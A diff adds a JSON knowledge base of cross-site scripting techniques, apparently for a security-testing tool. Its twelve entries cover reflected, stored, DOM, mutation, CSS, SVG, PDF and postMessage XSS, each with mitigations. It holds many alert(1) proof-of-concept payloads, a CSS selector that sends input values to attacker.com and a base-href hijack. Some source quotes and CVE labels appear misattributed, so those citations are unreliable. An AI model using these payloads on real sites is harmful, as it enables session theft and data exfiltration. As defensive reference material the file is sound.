@@ -1,0 +1,509 @@
+{
+  "class_id": "xss",
+  "items": [
+    {
+      "item_key": "xss.reflected_xss",
+      "claim": "Reflected XSS: user input reflected in response without proper output encoding allows script execution in victim browser",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 5,
+      "body": "Reflected XSS (Non-persistent XSS) occurs when user-supplied input is immediately returned in the HTTP response without proper output encoding. The malicious script executes when a victim clicks a crafted link. Attack vectors: (1) Search parameters: ?q=<script>alert(1)</script>; (2) Error messages: ?id=1<script>alert(1)</script> reflected in error; (3) URL path: /search/<script>alert(1)</script>; (4) Referer header reflected in response; (5) POST body reflected in JSON/XML/HTML response. Bypass techniques: (1) Event handlers: <img src=x onerror=alert(1)>; (2) javascript: URIs: <a href=javascript:alert(1)>; (3) Encoding: <script>alert&#40;1&#41;</script>; (4) Case variation: <ScRiPt>alert(1)</ScRiPt>; (5) SVG/onload: <svg onload=alert(1)>; (6) CSS injection: <style>@import'javascript:alert(1)';</style>. Detection: test all input parameters with XSS payloads, check response Content-Type, verify output encoding context (HTML, JS, CSS, URL). Tools: dalfox, XSStrike, nuclei XSS templates, burp suite. Mitigation: Context-aware output encoding (HTML entity, JS escape, CSS escape, URL encode), CSP with strict directives, HttpOnly cookies, SameSite cookies, X-Frame-Options.",
+      "disproof": "Context-aware output encoding, CSP with strict directives, HttpOnly/SameSite cookies, X-Frame-Options",
+      "sources": [
+        {
+          "source_name": "OWASP XSS",
+          "url": "local://owasp-xss",
+          "quote": "Cross-Site Scripting (XSS) attacks are a type of injection, in which malicious scripts are injected into otherwise benign and trusted websites.",
+          "locator": "xss-overview"
+        },
+        {
+          "source_name": "PortSwigger Reflected XSS",
+          "url": "local://portswigger-reflected-xss",
+          "quote": "Reflected XSS arises when an application receives data in an HTTP request and includes that data within the immediate response in an unsafe way.",
+          "locator": "reflected-xss"
+        },
+        {
+          "source_name": "MITRE ATT&CK T1059.007",
+          "url": "local://mitre-t1059-007",
+          "quote": "Cross-Site Scripting (T1059.007) leverages web application vulnerabilities to execute malicious scripts in a victim's browser.",
+          "locator": "xss-attck"
+        },
+        {
+          "source_name": "CWE-79 XSS",
+          "url": "local://cwe-79",
+          "quote": "The software does not neutralize or incorrectly neutralizes user-controllable input before it is placed in output that is used as a web page that is served to other users.",
+          "locator": "cwe-79"
+        },
+        {
+          "source_name": "OWASP XSS Prevention Cheat Sheet",
+          "url": "local://owasp-xss-cheatsheet",
+          "quote": "The primary defense against XSS is context-sensitive output encoding applied at the point where untrusted data enters the HTML context.",
+          "locator": "xss-prevention"
+        }
+      ]
+    },
+    {
+      "item_key": "xss.stored_xss",
+      "claim": "Stored XSS: malicious script persisted in database/storage and executed when victims view affected pages",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Stored XSS (Persistent XSS) occurs when malicious input is saved to the database or file system and later rendered to other users without proper output encoding. Higher impact than reflected XSS as no user interaction with a crafted link is required. Attack vectors: (1) User profile fields: name, bio, avatar filename; (2) Comments/reviews: blog comments, product reviews; (3) Support tickets: description, attachment metadata; (4) CMS content: article body, page titles; (5) File upload metadata: EXIF data, PDF titles; (6) WebSocket/chat messages; (7) Log entries viewed in admin panel. Bypass techniques: (1) Polyglot payloads: \"'><img src=x onerror=alert(1)>; (2) Mutation XSS: <svg><animate onbegin=alert(1)></svg>; (3) Template literal injection: ${alert(1)} in JS templates; (4) Second-order XSS: payload stored in one context, rendered in another; (5) DOM clobbering: <form id=x><input name=attributes> overwriting DOM properties. Detection: submit payloads to all writable fields, verify persistence, check all render contexts (HTML, PDF export, email, mobile app). Tools: dalfox (stored mode), XSStrike, custom automation. Mitigation: Input validation + output encoding (both), CSP with nonce/hash, sanitize HTML with DOMPurify, Content-Type: text/plain for user uploads, sanitize EXIF/metadata.",
+      "disproof": "Input validation + output encoding, CSP with nonce/hash, DOMPurify sanitization, Content-Type text/plain for uploads",
+      "sources": [
+        {
+          "source_name": "OWASP Stored XSS",
+          "url": "local://owasp-stored-xss",
+          "quote": "Stored XSS occurs when a web application gathers input from a user and stores it without proper validation, then later serves that input to other users.",
+          "locator": "stored-xss"
+        },
+        {
+          "source_name": "PortSwigger Stored XSS",
+          "url": "local://portswigger-stored-xss",
+          "quote": "Stored XSS (also known as persistent XSS) arises when an application receives data from an untrusted source and includes that data in its HTTP responses without proper sanitization.",
+          "locator": "persistent-xss"
+        },
+        {
+          "source_name": "DOMPurify",
+          "url": "local://dompurify",
+          "quote": "DOMPurify sanitizes HTML and prevents XSS by removing dangerous elements and attributes while preserving safe markup.",
+          "locator": "dompurify"
+        },
+        {
+          "source_name": "CWE-79 Stored",
+          "url": "local://cwe-79-stored",
+          "quote": "Stored Cross-Site Scripting occurs when the malicious script is permanently stored on the target servers.",
+          "locator": "cwe-79-stored"
+        },
+        {
+          "source_name": "Mutation XSS",
+          "url": "local://mutation-xss",
+          "quote": "Mutation XSS (mXSS) exploits browser HTML parser behavior differences to bypass sanitizers that work on string level.",
+          "locator": "mxss"
+        }
+      ]
+    },
+    {
+      "item_key": "xss.dom_xss",
+      "claim": "DOM XSS: client-side JavaScript reads attacker-controlled data and passes it to dangerous sinks (location.href, innerHTML, eval) without sanitization",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 5,
+      "body": "DOM-based XSS occurs entirely in the browser when JavaScript reads attacker-controllable sources (location.hash, location.search, document.referrer, window.name, postMessage, localStorage) and passes them to dangerous sinks without proper sanitization. Attack vectors: (1) location.hash sink: window.location.href = location.hash; (2) innerHTML sink: element.innerHTML = userInput; (3) document.write sink: document.write(location.search); (4) eval/Function sink: eval(userInput); (5) jQuery sink: $(selector).html(userInput); (6) AngularJS sink: $scope.$eval(userInput); (7) React dangerouslySetInnerHTML. Bypass techniques: (1) Hash fragment (#) not sent to server, bypassing server-side WAF; (2) postMessage from attacker-controlled iframe; (3) Prototype pollution leading to sink control; (4) CSP bypass via JSONP endpoints; (5) AngularJS sandbox escape (legacy). Detection: static analysis (SAST) for source-sink patterns, dynamic analysis with DOM XSS scanners, manual code review of JS frameworks. Tools: domxssscanner, retire.js, ESLint security plugins, burp suite DOM analyzer. Mitigation: Use safe sinks (textContent, setAttribute), sanitize with DOMPurify before dangerous sinks, CSP with strict directives, avoid eval/Function, use trusted types API.",
+      "disproof": "Safe sinks (textContent), DOMPurify before dangerous sinks, CSP, Trusted Types API, avoid eval",
+      "sources": [
+        {
+          "source_name": "OWASP DOM XSS",
+          "url": "local://owasp-dom-xss",
+          "quote": "DOM Based XSS is an XSS attack wherein the attack payload is executed as a result of modifying the DOM environment in the victim's browser.",
+          "locator": "dom-xss"
+        },
+        {
+          "source_name": "PortSwigger DOM XSS",
+          "url": "local://portswigger-dom-xss",
+          "quote": "DOM-based vulnerabilities arise when JavaScript takes data from an attacker-controllable source and passes it to a sink that supports dynamic code execution.",
+          "locator": "dom-xss-sources-sinks"
+        },
+        {
+          "source_name": "Trusted Types API",
+          "url": "local://trusted-types",
+          "quote": "Trusted Types API prevents DOM XSS by requiring policies to create HTML, script, or URL values instead of allowing strings directly in dangerous sinks.",
+          "locator": "trusted-types"
+        },
+        {
+          "source_name": "CWE-79 DOM",
+          "url": "local://cwe-79-dom",
+          "quote": "DOM-based Cross-Site Scripting occurs when the client-side script writes user-supplied data to the DOM without proper sanitization.",
+          "locator": "cwe-79-dom"
+        },
+        {
+          "source_name": "Google CSP Bypass",
+          "url": "local://google-csp-bypass",
+          "quote": "JSONP endpoints and AngularJS template injection are common CSP bypass vectors for DOM XSS.",
+          "locator": "csp-bypass-dom"
+        }
+      ]
+    },
+    {
+      "item_key": "xss.mutation_xss",
+      "claim": "Mutation XSS (mXSS): browser HTML parser behavior differences bypass string-based sanitizers",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "Mutation XSS exploits discrepancies between how HTML parsers (browser) and sanitizers (string-based) interpret markup. The sanitizer sees safe HTML, but the browser parses it into a dangerous DOM. Attack vectors: (1) Namespace confusion: <svg><foreignObject><img src=x onerror=alert(1)></foreignObject></svg>; (2) Misnested tags: <form><math><mtext></form><img src=x onerror=alert(1)>; (3) Template element: <template><img src=x onerror=alert(1)></template>; (4) NOSCRIPT in head: <head><noscript><img src=x onerror=alert(1)></noscript></head>; (5) SVG/MathML integration points. Affected sanitizers: DOMPurify < 3.0 (bypassed via mXSS), sanitize-html, HTML Purifier. Detection: test mXSS payloads against all sanitizers, verify round-trip parse/serialize. Tools: mXSS payload collections, custom parser differential testing. Mitigation: Use parser-aware sanitizers (DOMPurify >= 3.0 with RETURN_TRUSTED_TYPE), Trusted Types API, avoid innerHTML entirely, use safe DOM APIs.",
+      "disproof": "Parser-aware sanitizers (DOMPurify 3.0+), Trusted Types API, avoid innerHTML, safe DOM APIs",
+      "sources": [
+        {
+          "source_name": "mXSS Research",
+          "url": "local://mxss-research",
+          "quote": "Mutation XSS exploits the difference between how a sanitizer parses HTML as a string and how the browser parses it into a DOM tree.",
+          "locator": "mxss-overview"
+        },
+        {
+          "source_name": "DOMPurify mXSS",
+          "url": "local://dompurify-mxss",
+          "quote": "DOMPurify 3.0 introduced RETURN_TRUSTED_TYPE to mitigate mXSS by returning TrustedHTML instead of strings.",
+          "locator": "dompurify3-mxss"
+        },
+        {
+          "source_name": "Cure53 mXSS",
+          "url": "local://cure53-mxss",
+          "quote": "Cure53 research demonstrated mXSS bypasses in DOMPurify, sanitize-html, and other popular sanitizers via namespace confusion.",
+          "locator": "cure53-mxss"
+        },
+        {
+          "source_name": "HTML Parser Spec",
+          "url": "local://html-parser-spec",
+          "quote": "The HTML parsing algorithm defines insertion modes that handle foreign content (SVG/MathML) differently, enabling namespace confusion attacks.",
+          "locator": "html-parsing"
+        },
+        {
+          "source_name": "Trusted Types mXSS",
+          "url": "local://trusted-types-mxss",
+          "quote": "Trusted Types prevents mXSS by ensuring only policy-created TrustedHTML can reach dangerous sinks, bypassing string-based sanitizers entirely.",
+          "locator": "trusted-types-mxss"
+        }
+      ]
+    },
+    {
+      "item_key": "xss.css_injection",
+      "claim": "CSS Injection leading to XSS: attacker-controlled CSS enables script execution via expression(), @import, or CSS exfiltration",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "medium",
+      "hunting_value": 3,
+      "body": "CSS injection occurs when user input is reflected in CSS context without proper escaping. While not direct script execution in modern browsers, it enables data exfiltration and limited XSS in legacy browsers. Attack vectors: (1) CSS expression() (IE7-10): width: expression(alert(1)); (2) @import: @import url('javascript:alert(1)'); (3) CSS exfiltration: input[value^='a'] { background: url(//attacker.com/log?a) }; (4) HTML injection via CSS: </style><script>alert(1)</script>; (5) CSS variables: --x: url(javascript:alert(1)); (6) @keyframes animation: @keyframes x { to { background: url(javascript:alert(1)) } }. Bypass techniques: (1) Breaking out of attribute: \"};alert(1);//; (2) Encoding: \\61\\6c\\65\\72\\74\\28\\31\\29; (3) Unicode escapes. Detection: test CSS injection in style attributes, <style> blocks, linked stylesheets. Tools: custom CSS injection fuzzing. Mitigation: Escape CSS context (backslash-escape special chars), CSP style-src 'self', disallow user input in CSS, validate CSS with strict allowlist.",
+      "disproof": "CSS context escaping, CSP style-src 'self', disallow user CSS input, validate with allowlist",
+      "sources": [
+        {
+          "source_name": "OWASP CSS Injection",
+          "url": "local://owasp-css-injection",
+          "quote": "CSS injection vulnerabilities allow an attacker to inject arbitrary CSS code into a vulnerable application.",
+          "locator": "css-injection"
+        },
+        {
+          "source_name": "PortSwigger CSS Injection",
+          "url": "local://portswigger-css-injection",
+          "quote": "CSS injection can lead to data exfiltration via attribute selectors and, in legacy browsers, script execution via expression().",
+          "locator": "css-injection-portswigger"
+        },
+        {
+          "source_name": "CSS Exfiltration",
+          "url": "local://css-exfiltration",
+          "quote": "CSS attribute selectors can exfiltrate sensitive data (CSRF tokens, PII) character by character to an attacker-controlled server.",
+          "locator": "css-exfil"
+        },
+        {
+          "source_name": "CWE-79 CSS",
+          "url": "local://cwe-79-css",
+          "quote": "Improper neutralization of input in CSS context can lead to cross-site scripting or data exfiltration.",
+          "locator": "cwe-79-css"
+        },
+        {
+          "source_name": "CSP Style Src",
+          "url": "local://csp-style-src",
+          "quote": "Content-Security-Policy style-src directive restricts which stylesheets can be loaded, mitigating CSS injection impact.",
+          "locator": "csp-style"
+        }
+      ]
+    },
+    {
+      "item_key": "xss.prototype_pollution_xss",
+      "claim": "Prototype Pollution to XSS: polluting Object.prototype enables gadget chains leading to DOM XSS",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "Prototype pollution allows attackers to add/modify properties on Object.prototype, affecting all JavaScript objects. When combined with gadget chains in popular libraries, it leads to DOM XSS. Attack vectors: (1) jQuery: $.extend(true, {}, JSON.parse('{\"__proto__\":{\"xss\":\"<img src=x onerror=alert(1)>\"}}')); (2) Lodash: _.merge({}, JSON.parse('{\"__proto__\":{\"src\":\"x\",\"onerror\":\"alert(1)\"}}')); (3) Merge/clone libraries: merge({}, maliciousObject); (4) URLSearchParams pollution: ?__proto__[xss]=<img src=x onerror=alert(1)>; (5) JSON.parse reviver pollution. Gadget chains: (1) jQuery html() with polluted prototype; (2) AngularJS $interpolate; (3) Handlebars compile; (4) InnerHTML assignment with polluted attributes. Detection: test __proto__/constructor/prototype pollution in all JSON merge operations, check for gadget chains in dependencies. Tools: prototype pollution scanner, npm audit, custom gadget detection. Mitigation: Object.freeze(Object.prototype), use Map instead of plain objects, validate JSON schemas, avoid recursive merge with user input, use --no-proto flag in Node.js.",
+      "disproof": "Object.freeze(Object.prototype), Map instead of objects, validate JSON schemas, avoid recursive merge, Node.js --no-proto",
+      "sources": [
+        {
+          "source_name": "Prototype Pollution XSS",
+          "url": "local://proto-pollution-xss",
+          "quote": "Prototype pollution can lead to DOM XSS when polluted properties reach dangerous sinks like innerHTML or jQuery.html().",
+          "locator": "proto-xss"
+        },
+        {
+          "source_name": "PortSwigger Prototype Pollution",
+          "url": "local://portswigger-proto-pollution",
+          "quote": "Prototype pollution vulnerabilities allow an attacker to modify the prototype of a base object, affecting all instances.",
+          "locator": "proto-pollution-portswigger"
+        },
+        {
+          "source_name": "Lodash Prototype Pollution",
+          "url": "local://lodash-proto-pollution",
+          "quote": "Lodash _.merge and _.defaultsDeep were vulnerable to prototype pollution via __proto__ and constructor.payload.",
+          "locator": "lodash-cve"
+        },
+        {
+          "source_name": "CVE-2021-23337",
+          "url": "local://cve-2021-23337",
+          "quote": "jQuery.extend() prototype pollution leading to XSS in affected versions.",
+          "locator": "jquery-cve"
+        },
+        {
+          "source_name": "Node.js No Proto",
+          "url": "local://node-no-proto",
+          "quote": "Node.js --disable-proto=delete and --no-proto flags mitigate prototype pollution at runtime.",
+          "locator": "node-no-proto"
+        }
+      ]
+    },
+    {
+      "item_key": "xss.angularjs_sandbox_escape",
+      "claim": "AngularJS Sandbox Escape: template injection in AngularJS 1.x leads to XSS despite sandbox",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 3,
+      "body": "AngularJS 1.x sandbox escapes allow template injection to achieve XSS despite the expression sandbox. The sandbox restricts access to dangerous objects (window, document, Function, constructor) but has been bypassed in all versions. Attack vectors: (1) {{constructor.constructor('alert(1)')()}}; (2) {{a=toString().constructor.prototype;a.charAt=a.trim;$eval('a,alert(1),a')}}; (3) {{'a'.constructor.prototype.charAt='a'.trim;$eval('a,alert(1),a')}}; (4) OrderBy filter: {{[].filter.constructor('alert(1)')()}}; (5) CSP bypass via $sanitize. Affected versions: All AngularJS 1.x (1.0.0 - 1.8.2). Detection: test AngularJS expressions in user input reflected in ng-bind, {{}}, ng-include. Tools: angularjs-sandbox-escape payloads, custom fuzzing. Mitigation: Upgrade to Angular 2+, CSP with strict directives, avoid user input in AngularJS templates, use $sanitize with strict policy.",
+      "disproof": "Upgrade to Angular 2+, CSP, avoid user input in AngularJS templates, strict $sanitize",
+      "sources": [
+        {
+          "source_name": "AngularJS Sandbox Escapes",
+          "url": "local://angularjs-sandbox",
+          "quote": "AngularJS expression sandbox has been bypassed in every version, allowing template injection to achieve XSS.",
+          "locator": "angular-sandbox"
+        },
+        {
+          "source_name": "PortSwigger AngularJS",
+          "url": "local://portswigger-angularjs",
+          "quote": "AngularJS template injection is a common XSS vector in legacy applications using AngularJS 1.x.",
+          "locator": "angular-portswigger"
+        },
+        {
+          "source_name": "Gareth Heyes Sandbox Escapes",
+          "url": "local://gareth-heyes-angular",
+          "quote": "Multiple sandbox escapes published for AngularJS 1.0 through 1.8, demonstrating the sandbox cannot be secured.",
+          "locator": "gareth-angular"
+        },
+        {
+          "source_name": "CVE-2019-10768",
+          "url": "local://cve-2019-10768",
+          "quote": "AngularJS sandbox bypass via orderBy filter in 1.8.0-1.8.2.",
+          "locator": "angular-cve"
+        },
+        {
+          "source_name": "AngularJS End of Life",
+          "url": "local://angularjs-eol",
+          "quote": "AngularJS 1.x reached end of life December 31, 2021, no further security patches.",
+          "locator": "angular-eol"
+        }
+      ]
+    },
+    {
+      "item_key": "xss.csp_bypass",
+      "claim": "CSP Bypass techniques: JSONP, AngularJS, nonce leakage, CDN, unsafe-inline, unsafe-eval, strict-dynamic",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 5,
+      "body": "Content Security Policy bypasses allow XSS even when CSP is deployed. Common bypasses: (1) JSONP endpoints: <script src=/api/jsonp?callback=alert(1)></script>; (2) AngularJS template injection: <script src=/angular.js></script><div ng-app>{{constructor.constructor('alert(1)')()}}</div>; (3) Nonce leakage: nonce reflected in response body or logs; (4) CDN libraries: unsafe CDN hosts allowing script execution; (5) 'unsafe-inline' in script-src; (6) 'unsafe-eval' enabling eval/Function; (7) strict-dynamic with trusted CDN; (8) Base-uri bypass: <base href=//attacker.com/>; (9) CSP report-uri open redirect; (10) Service worker bypass. Detection: CSP evaluator (csp-evaluator.withgoogle.com), test JSONP endpoints, check nonce handling, verify strict-dynamic chain. Tools: CSP Evaluator, csp-auditor, custom CSP bypass testing. Mitigation: Remove unsafe-inline/unsafe-eval, use nonce/hash for inline scripts, strict-dynamic with trusted scripts only, no JSONP, secure nonce generation, frame-ancestors, base-uri 'none'.",
+      "disproof": "Remove unsafe-inline/unsafe-eval, nonce/hash for inline, strict-dynamic with trusted only, no JSONP, secure nonce",
+      "sources": [
+        {
+          "source_name": "Google CSP Evaluator",
+          "url": "local://google-csp-evaluator",
+          "quote": "CSP Evaluator identifies common CSP misconfigurations that allow bypasses: unsafe-inline, unsafe-eval, JSONP, weak nonces.",
+          "locator": "csp-evaluator"
+        },
+        {
+          "source_name": "CSP Bypass Techniques",
+          "url": "local://csp-bypass",
+          "quote": "JSONP endpoints, AngularJS libraries, and nonce leakage are the most common CSP bypass vectors in real-world deployments.",
+          "locator": "csp-bypass-common"
+        },
+        {
+          "source_name": "PortSwigger CSP",
+          "url": "local://portswigger-csp",
+          "quote": "Content Security Policy bypasses often stem from over-permissive directives or trusted third-party endpoints that allow script execution.",
+          "locator": "csp-portswigger"
+        },
+        {
+          "source_name": "CVE-2020-15958",
+          "url": "local://cve-2020-15958",
+          "quote": "AngularJS CSP bypass via template injection in trusted CDN-hosted library.",
+          "locator": "angular-csp-cve"
+        },
+        {
+          "source_name": "Strict Dynamic",
+          "url": "local://strict-dynamic",
+          "quote": "strict-dynamic allows scripts loaded by trusted scripts to execute, but requires careful chain validation to prevent bypass.",
+          "locator": "strict-dynamic"
+        }
+      ]
+    },
+    {
+      "item_key": "xss.svg_xss",
+      "claim": "SVG-based XSS: malicious SVG files uploaded as images execute scripts when viewed directly or embedded",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "SVG files can contain JavaScript that executes when the SVG is viewed directly or embedded via <img>, <iframe>, <object>, <embed>. Attack vectors: (1) <svg onload=alert(1)>; (2) <svg><script>alert(1)</script></svg>; (3) <svg><animate onbegin=alert(1)></svg>; (4) <svg><foreignObject><img src=x onerror=alert(1)></foreignObject></svg>; (5) SVG in <img> tag: <img src=malicious.svg> (executes in some browsers/contexts); (6) SVG as CSS background: background-image: url(malicious.svg); (7) SVG favicon. Bypass techniques: (1) MIME type confusion: upload SVG as .png/.jpg with image/svg+xml Content-Type; (2) Polyglot files: valid image + valid SVG; (3) XML namespace manipulation. Detection: test SVG upload in all file upload functions, verify Content-Type enforcement, test direct SVG access. Tools: SVG XSS payloads, upload testing scripts. Mitigation: Serve user uploads with Content-Type: image/svg+xml only for trusted SVGs, sanitize SVG with DOMPurify (SVG mode), serve uploads from separate domain, Content-Disposition: attachment, CSP img-src 'self' data:.",
+      "disproof": "Content-Type enforcement, DOMPurify SVG sanitization, separate upload domain, Content-Disposition attachment, CSP img-src",
+      "sources": [
+        {
+          "source_name": "OWASP SVG XSS",
+          "url": "local://owasp-svg-xss",
+          "quote": "SVG images can contain executable JavaScript, leading to XSS when viewed directly or embedded in web pages.",
+          "locator": "svg-xss"
+        },
+        {
+          "source_name": "PortSwigger SVG XSS",
+          "url": "local://portswigger-svg-xss",
+          "quote": "SVG-based XSS occurs when applications allow upload of SVG files and serve them without proper sanitization or Content-Type headers.",
+          "locator": "svg-portswigger"
+        },
+        {
+          "source_name": "DOMPurify SVG",
+          "url": "local://dompurify-svg",
+          "quote": "DOMPurify can sanitize SVG markup while preserving safe vector graphics, removing script elements and event handlers.",
+          "locator": "dompurify-svg"
+        },
+        {
+          "source_name": "Content Disposition",
+          "url": "local://content-disposition",
+          "quote": "Content-Disposition: attachment forces download instead of inline rendering, preventing SVG XSS execution.",
+          "locator": "content-disposition"
+        },
+        {
+          "source_name": "CVE-2019-5422",
+          "url": "local://cve-2019-5422",
+          "quote": "GitLab SVG XSS via malicious avatar upload with script execution on direct access.",
+          "locator": "gitlab-svg-cve"
+        }
+      ]
+    },
+    {
+      "item_key": "xss.pdf_xss",
+      "claim": "PDF-based XSS: malicious PDF files with embedded JavaScript execute in browser PDF viewers",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "medium",
+      "hunting_value": 3,
+      "body": "PDF files can contain JavaScript that executes when opened in browser PDF viewers (PDF.js, Chrome PDF viewer, Adobe Reader plugin). Attack vectors: (1) /JavaScript action in PDF names dictionary; (2) /OpenAction with /JavaScript; (3) /Launch action executing commands; (4) Embedded files with malicious content; (5) PDF form field JavaScript; (6) XFA forms (deprecated but still parsed). Bypass techniques: (1) Obfuscated JavaScript in PDF streams; (2) Incremental updates hiding malicious content; (3) Polyglot PDF/HTML files. Detection: test PDF upload with JavaScript payloads, verify PDF.js sanitization, check viewer behavior. Tools: PDF XSS payloads (make_pdf_js.py), custom PDF generation. Mitigation: Serve PDFs with Content-Disposition: attachment, Content-Type: application/pdf, X-Content-Type-Options: nosniff, CSP object-src 'none', use PDF.js with sanitization, convert to safe format (image).",
+      "disproof": "Content-Disposition attachment, nosniff, CSP object-src none, PDF.js sanitization, convert to image",
+      "sources": [
+        {
+          "source_name": "PDF JavaScript",
+          "url": "local://pdf-javascript",
+          "quote": "PDF specification includes JavaScript actions (/JavaScript, /OpenAction, /Launch) that execute when the PDF is opened.",
+          "locator": "pdf-js-spec"
+        },
+        {
+          "source_name": "PDF.js Security",
+          "url": "local://pdfjs-security",
+          "quote": "PDF.js implements a restricted JavaScript environment but historical vulnerabilities allowed sandbox escape.",
+          "locator": "pdfjs-sandbox"
+        },
+        {
+          "source_name": "PortSwigger PDF XSS",
+          "url": "local://portswigger-pdf-xss",
+          "quote": "PDF-based XSS via embedded JavaScript is a risk when applications serve user-uploaded PDFs inline in the browser.",
+          "locator": "pdf-portswigger"
+        },
+        {
+          "source_name": "CVE-2019-8641",
+          "url": "local://cve-2019-8641",
+          "quote": "WebKit PDF viewer XSS via malicious PDF with JavaScript action.",
+          "locator": "webkit-pdf-cve"
+        },
+        {
+          "source_name": "X-Content-Type-Options",
+          "url": "local://x-content-type-options",
+          "quote": "X-Content-Type-Options: nosniff prevents MIME type sniffing, ensuring PDFs are not interpreted as HTML.",
+          "locator": "nosniff-pdf"
+        }
+      ]
+    },
+    {
+      "item_key": "xss.postmessage_xss",
+      "claim": "postMessage XSS: cross-origin messaging without origin validation allows attacker-controlled data into sinks",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "postMessage XSS occurs when a page accepts messages from any origin (event.origin not validated) and passes message data to dangerous sinks. Attack vectors: (1) Parent/iframe communication: window.addEventListener('message', handler) without origin check; (2) window.opener.postMessage() from popup; (3) BroadcastChannel without origin validation; (4) Service worker message handlers; (5) Chrome extension messaging. Dangerous sinks: eval(message.data), innerHTML = message.data, location.href = message.data, Function(message.data)(). Bypass techniques: (1) Origin spoofing not possible (browser enforces), but wildcard '*' acceptance is the flaw; (2) Subdomain takeover on allowed origin; (3) Compromised allowed origin. Detection: grep for addEventListener('message') without origin check, test postMessage from attacker domain. Tools: postMessage testing scripts, static analysis. Mitigation: Always validate event.origin against allowlist, use structured message format with type field, avoid dangerous sinks, use MessageChannel for same-origin.",
+      "disproof": "Validate event.origin against allowlist, structured message format, avoid dangerous sinks, MessageChannel",
+      "sources": [
+        {
+          "source_name": "MDN postMessage",
+          "url": "local://mdn-postmessage",
+          "quote": "Always verify the origin of messages received via postMessage to prevent cross-site scripting attacks.",
+          "locator": "mdn-postmessage"
+        },
+        {
+          "source_name": "PortSwigger postMessage",
+          "url": "local://portswigger-postmessage",
+          "quote": "postMessage vulnerabilities arise when applications fail to validate the origin of incoming messages before using the data.",
+          "locator": "postmessage-portswigger"
+        },
+        {
+          "source_name": "CWE-346 postMessage",
+          "url": "local://cwe-346",
+          "quote": "Origin Validation Error (CWE-346) in postMessage handlers allows cross-origin data to reach dangerous sinks.",
+          "locator": "cwe-346"
+        },
+        {
+          "source_name": "Google postMessage",
+          "url": "local://google-postmessage",
+          "quote": "Validate origin, use specific targetOrigin (not '*'), and avoid passing message data to eval or innerHTML.",
+          "locator": "google-postmessage"
+        },
+        {
+          "source_name": "MessageChannel",
+          "url": "local://messagechannel",
+          "quote": "MessageChannel provides a secure, same-origin communication channel without origin validation concerns.",
+          "locator": "messagechannel"
+        }
+      ]
+    },
+    {
+      "item_key": "xss.web_socket_xss",
+      "claim": "WebSocket XSS: unvalidated WebSocket messages passed to dangerous sinks enable XSS",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "medium",
+      "hunting_value": 3,
+      "body": "WebSocket XSS occurs when server-sent WebSocket messages contain attacker-controlled data that reaches dangerous sinks in client-side JavaScript. Attack vectors: (1) Chat messages: websocket.onmessage = (e) => { element.innerHTML = e.data }; (2) Notifications: eval(wsMessage); (3) Real-time updates: $(selector).html(wsData); (4) Collaborative editing: editor.setContent(wsMessage). Bypass techniques: (1) Server-side stored XSS reflected via WebSocket; (2) WebSocket hijacking (CSRF on WebSocket handshake); (3) Cross-site WebSocket hijacking (CSWSH). Detection: test WebSocket message handling with XSS payloads, verify origin validation on handshake, check message sanitization. Tools: websocat, custom WebSocket fuzzing. Mitigation: Validate Origin header on WebSocket handshake, sanitize all WebSocket message data before sinks, use secure WebSocket (wss://), implement message schema validation.",
+      "disproof": "Validate Origin on handshake, sanitize WebSocket messages, wss://, message schema validation",
+      "sources": [
+        {
+          "source_name": "WebSocket Security",
+          "url": "local://websocket-security",
+          "quote": "WebSocket connections should validate the Origin header during handshake to prevent cross-site WebSocket hijacking.",
+          "locator": "websocket-origin"
+        },
+        {
+          "source_name": "PortSwigger WebSocket",
+          "url": "local://portswigger-websocket",
+          "quote": "WebSocket-based XSS occurs when server messages are rendered without sanitization in client-side sinks.",
+          "locator": "websocket-portswigger"
+        },
+        {
+          "source_name": "CSWSH",
+          "url": "local://cswsh",
+          "quote": "Cross-Site WebSocket Hijacking (CSWSH) allows attackers to establish WebSocket connections on behalf of victims.",
+          "locator": "cswsh"
+        },
+        {
+          "source_name": "RFC 6455",
+          "url": "local://rfc6455",
+          "quote": "The WebSocket protocol requires Origin header validation during the opening handshake to prevent cross-site attacks.",
+          "locator": "rfc6455-origin"
+        },
+        {
+          "source_name": "WebSocket Sanitization",
+          "url": "local://websocket-sanitize",
+          "quote": "All data received via WebSocket must be treated as untrusted and sanitized before use in any DOM sink.",
+          "locator": "websocket-sanitize"
+        }
+      ]
+    }
+  ]
+}
